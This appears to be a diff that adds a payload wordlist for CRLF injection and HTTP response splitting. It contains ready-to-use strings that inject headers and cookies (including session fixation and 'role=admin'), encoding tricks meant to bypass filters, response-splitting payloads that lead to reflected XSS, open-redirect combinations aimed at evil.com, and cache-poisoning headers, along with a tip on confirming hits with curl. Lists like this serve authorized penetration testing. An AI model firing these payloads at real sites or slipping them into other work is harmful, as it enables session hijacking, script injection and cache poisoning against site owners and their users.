@@ -1,0 +1,30 @@
+# CRLF Injection / HTTP Response Splitting Payloads
+# Inject %0d%0a (CR LF) into anything reflected into a response header: redirect
+# targets, Location, Set-Cookie, custom headers, cache keys.
+
+# ── Header injection (add a header) ───────────────────────────────────────────
+%0d%0aX-Injected-Header:injected
+%0d%0aSet-Cookie:sessionid=attacker
+%0d%0aSet-Cookie:role=admin
+
+# ── Encoding variants (bypass naive filters) ─────────────────────────────────
+%0D%0A
+%0d%0a
+%E5%98%8A%E5%98%8D            # unicode CR/LF normalization bypass (ê˜Š ê˜)
+\r\n
+%23%0d%0a                     # prefixed with #
+%250d%250a                    # double-url-encoded
+
+# ── Response splitting → reflected XSS (older/edge-cached stacks) ─────────────
+%0d%0aContent-Length:0%0d%0a%0d%0a<script>alert(document.domain)</script>
+%0d%0a%0d%0a<html><script>alert(1)</script>
+
+# ── Open-redirect + CRLF combo (Location header) ──────────────────────────────
+/redirect?url=%0d%0aSet-Cookie:x=1
+/redirect?url=https://evil.com%0d%0aX-Injected:1
+
+# ── Cache poisoning via injected cache headers ────────────────────────────────
+%0d%0aCache-Control:public,max-age=99999
+
+# Confirm: the injected header/cookie must appear in the RAW response
+# (curl -si). A reflected value inside the BODY is XSS/HTMLi, not CRLF.
